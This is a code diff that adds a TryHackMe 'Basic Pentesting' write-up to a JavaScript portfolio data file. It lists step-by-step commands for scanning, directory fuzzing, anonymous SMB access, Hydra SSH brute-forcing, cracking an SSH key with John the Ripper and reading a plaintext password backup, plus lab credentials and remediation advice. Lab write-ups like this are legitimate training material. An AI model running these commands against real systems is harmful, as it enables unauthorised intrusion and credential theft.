@@ -331,4 +331,69 @@ const writeupsData = [
       "Navigated from the high-level OpenVAS report overview into the timestamped scan run to access tabbed Operating Systems, Hosts, and Results views.",
     ],
   },
+   {
+    id: "basic-pentesting",
+    title: "Basic Pentesting",
+    platform: "TryHackMe",
+    category: "Penetration Testing & PrivEsc",
+    date: "2026-12-19",
+    assignment: "Black-Box Pentest Report",
+    achievementUrl:
+      "https://tryhackme.com/room/basicpentestingjt?utm_campaign=social_share&utm_medium=social&utm_content=share-completed-room&utm_source=copy&share_date=2026-12-19&sharerId=64c3833c7267cf005597bec1",
+    summary:
+      "Full black-box compromise of target 10.48.179.180 from an unauthenticated external position to root. Chained port/service discovery, web directory fuzzing, sensitive developer notes, anonymous SMB enumeration, online SSH brute-forcing, world-readable private key exfiltration, offline passphrase cracking, and plaintext credential discovery in a sudo-privileged account.",
+    tools: ["Nmap", "Gobuster", "smbclient", "Hydra", "SSH", "ssh2john", "John the Ripper"],
+    techniques: [
+      "Port & Service Discovery",
+      "Web Directory Enumeration",
+      "Anonymous SMB Share Enumeration",
+      "Online SSH Brute-Forcing (Hydra)",
+      "SSH Private Key Exfiltration",
+      "Offline Key Passphrase Cracking",
+      "Privilege Escalation via Sudo & Plaintext Backup",
+    ],
+    keyFindings: [
+      {
+        task: "Port & Service Discovery",
+        objective: "Map exposed network services and versions on 10.48.179.180.",
+        payload: "nmap -sV 10.48.179.180",
+        result: "Open ports: 22 (OpenSSH 8.2p1), 80 (Apache 2.4.41), 139/445 (Samba 4.6.2), 8009 (Apache Jserv 1.3), 8080 (Apache Tomcat 9.0.7).",
+      },
+      {
+        task: "Web Enumeration (/development)",
+        objective: "Discover hidden directories and inspect exposed developer notes.",
+        payload: "gobuster dir -u http://10.48.179.180 -w /usr/share/wordlists/dirb/common.txt -t 40",
+        result: "Found /development/ with directory listing enabled. dev.txt noted Apache Struts 2.5.12 and SMB setup; j.txt revealed user 'J' had a weak, easily cracked password.",
+      },
+      {
+        task: "Anonymous SMB Share Inspection",
+        objective: "List and read unauthenticated SMB shares to confirm valid usernames.",
+        payload: "smbclient -L //10.48.179.180/ -N && smbclient //10.48.179.180/Anonymous -N",
+        result: "Retrieved staff.txt signed by 'Kay' addressing 'Jan', confirming local usernames: jan and kay.",
+      },
+      {
+        task: "Initial Foothold (SSH Brute-Force)",
+        objective: "Recover user jan's weak SSH password and establish a remote shell.",
+        payload: "hydra -l jan -P /usr/share/wordlists/rockyou.txt -t 4 10.48.179.180 ssh",
+        result: "Credentials: jan:armando | Shell opened as uid=1001(jan) on Ubuntu 20.04.6 LTS.",
+      },
+      {
+        task: "Privilege Escalation (SSH Key & Passphrase Cracking)",
+        objective: "Locate a readable private key for kay, crack its passphrase offline, and authenticate.",
+        payload: "ssh2john id_rsa > /tmp/hash.txt && john --wordlist=/usr/share/wordlists/rockyou.txt /tmp/hash.txt",
+        result: "/home/kay/.ssh/id_rsa was world-readable (-rw-r--r--). Cracked passphrase: beeswax | Logged in as uid=1000(kay) in group 27(sudo).",
+      },
+      {
+        task: "Root Access (Plaintext Password Backup)",
+        objective: "Locate credentials enabling full sudo elevation to root.",
+        payload: "cat /home/kay/pass.bak",
+        result: "Password: heresareallystrongpasswordthatfollowsthepasswordpolicy$$ (grants full root via sudo -i).",
+      },
+    ],
+    challengesAndResolutions: [
+      "Confirmed jan lacked sudo privileges via 'sudo -l'; pivoted to local filesystem enumeration and discovered kay's world-readable SSH private key.",
+      "Bypassed SSH key encryption by converting id_rsa with ssh2john and cracking the weak passphrase (beeswax) offline with John the Ripper in under a second.",
+      "Documented 8 total findings (overall risk: Critical) with prioritized remediation steps—including pam_pwquality password policies, chmod 700/600 on ~/.ssh and id_rsa, disabling SMB anonymous access, Options -Indexes on Apache, and patching Struts 2.5.12 / Tomcat 9.0.7 / AJP 8009.",
+    ],
+  },
 ];
